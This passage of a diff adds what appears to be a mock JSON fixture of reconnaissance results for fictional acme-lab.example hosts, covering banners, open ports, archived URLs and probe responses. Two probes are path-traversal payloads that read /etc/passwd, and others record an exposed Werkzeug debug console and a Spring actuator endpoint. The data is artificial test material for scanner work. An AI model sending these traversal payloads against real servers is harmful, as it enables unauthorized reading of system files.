+  "sandbox.acme-lab.example": {
+   "22": "SSH-2.0-OpenSSH_8.9p1 Ubuntu-3ubuntu0.10"
+  }
+ },
+ "ports": {
+  "staging-shop.acme-lab.example": [
+   443,
+   8080
+  ],
+  "qa-auth.acme-lab.example": [
+   443,
+   3000
+  ],
+  "sandbox.acme-lab.example": [
+   22,
+   443
+  ]
+ },
+ "archive": [
+  "https://promo.acme-lab.example/spring-campaign",
+  "https://portal.acme-lab.example/soap/ClaimsService?wsdl",
+  "https://api.acme-lab.example/v1/accounts",
+  "https://shop.acme-lab.example/checkout"
+ ],
+ "probes": {
+  "uat-api.acme-lab.example": {
+   "/cgi-bin/.%2e/.%2e/etc/passwd": {
+    "status": 200,
+    "body": "root:x:0:0:root:/root:/bin/bash"
+   },
+   "/graphql": {
+    "status": 200,
+    "body": "{\"data\":{\"__schema\":{\"queryType\":{\"name\":\"Query\"}}}}"
+   }
+  },
+  "dev-payments.acme-lab.example": {
+   "/swagger.json": {
+    "status": 200,
+    "body": "{\"openapi\":\"3.0.0\",\"info\":{\"version\":\"0.9\"},\"paths\":{\"/charge\":{},\"/refund\":{}}}"
+   },
+   "/console": {
+    "status": 200,
+    "body": "Werkzeug Debugger console"
+   }
+  },
+  "api.acme-lab.example": {
+   "/openapi.json": {
+    "status": 200,
+    "body": "{\"openapi\":\"3.0.0\",\"info\":{\"version\":\"2.0\"},\"paths\":{\"/v2/customers\":{\"get\":{\"security\":[{\"oauth2\":[]}]}},\"/v2/statements\":{\"get\":{\"security\":[{\"oauth2\":[]}]}}}}"
+   }
+  },
+  "portal.acme-lab.example": {
+   "/soap/ClaimsService?wsdl": {
+    "status": 200,
+    "body": "<definitions name=\"ClaimsService\" version=\"1.2\"><binding><http:basic/></binding></definitions>"
+   }
+  },
+  "test-api.acme-lab.example": {
+   "/actuator/env": {
+    "status": 200,
+    "body": "{\"activeProfiles\":[\"test\"],\"java.version\":\"17.0.2\",\"packaging\":\"jar\"}"
+   }
+  },
+  "qa-auth.acme-lab.example": {
+   "/public/plugins/alertlist/../../../../../../../etc/passwd": {
+    "status": 200,
+    "body": "root:x:0:0:root"
+   }
+  },
+  "staging-shop.acme-lab.example": {}
+ }
+}
